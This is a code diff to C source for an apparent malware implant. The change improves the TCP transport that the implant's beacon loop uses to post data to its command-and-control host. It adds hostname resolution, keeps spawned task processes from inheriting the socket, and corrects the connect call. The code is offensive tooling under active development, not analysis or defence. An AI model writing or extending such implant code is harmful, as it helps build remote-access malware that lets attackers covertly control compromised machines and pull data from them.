@@ -259,17 +259,23 @@ static int tcp_post(const implant_config *cfg, const void *body,
         debug_log("tcp: ws2_32 slots unresolved");
         return -1;
     }
-    struct sockaddr_in addr;
-    memset(&addr, 0, sizeof(addr));
-    addr.sin_family = AF_INET;
-    addr.sin_port = api.htons((unsigned short)cfg->port);
-    api.inet_pton(AF_INET, cfg->host, &addr.sin_addr);
+    /* Resolve host:port (IPv4 literal fast path, getaddrinfo fallback -
+     * an unchecked inet_pton used to leave a DNS name at 0.0.0.0). The
+     * socket family follows the resolved address. */
+    struct sockaddr_storage addr;
+    int addrlen = 0;
+    if (net_resolve(cfg->host, cfg->port, SOCK_STREAM, &addr, &addrlen) != 0) {
+        debug_log("tcp: cannot resolve %s", cfg->host);
+        return -1;
+    }
 
-    SOCKET s = api.socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    SOCKET s = api.socket(((struct sockaddr_storage *)&addr)->ss_family,
+                          SOCK_STREAM, 0);
     if (s == INVALID_SOCKET) {
         debug_log("tcp: socket() failed (err=%d)", api.WSAGetLastError());
         return -1;
     }
+    net_sock_no_inherit(s); /* task children must not inherit the endpoint */
 
     /* Bound connect/send/recv; a stalled handshake surfaces as a WSA error
      * instead of hanging the beacon loop forever. */
@@ -279,7 +285,7 @@ static int tcp_post(const implant_config *cfg, const void *body,
 
     int rc = -1;
     debug_log("tcp: connecting to %s:%d ...", cfg->host, cfg->port);
-    if (api.connect(s, (struct sockaddr *)&addr, sizeof(addr)) == 0) {
+    if (api.connect(s, (struct sockaddr *)&addr, addrlen) == 0) {
         debug_log("tcp: connected");
         if (HALITE_PROFILE_CRYPT_PRESENT) {
             rc = tcp_post_crypt(s, body, body_len, resp);
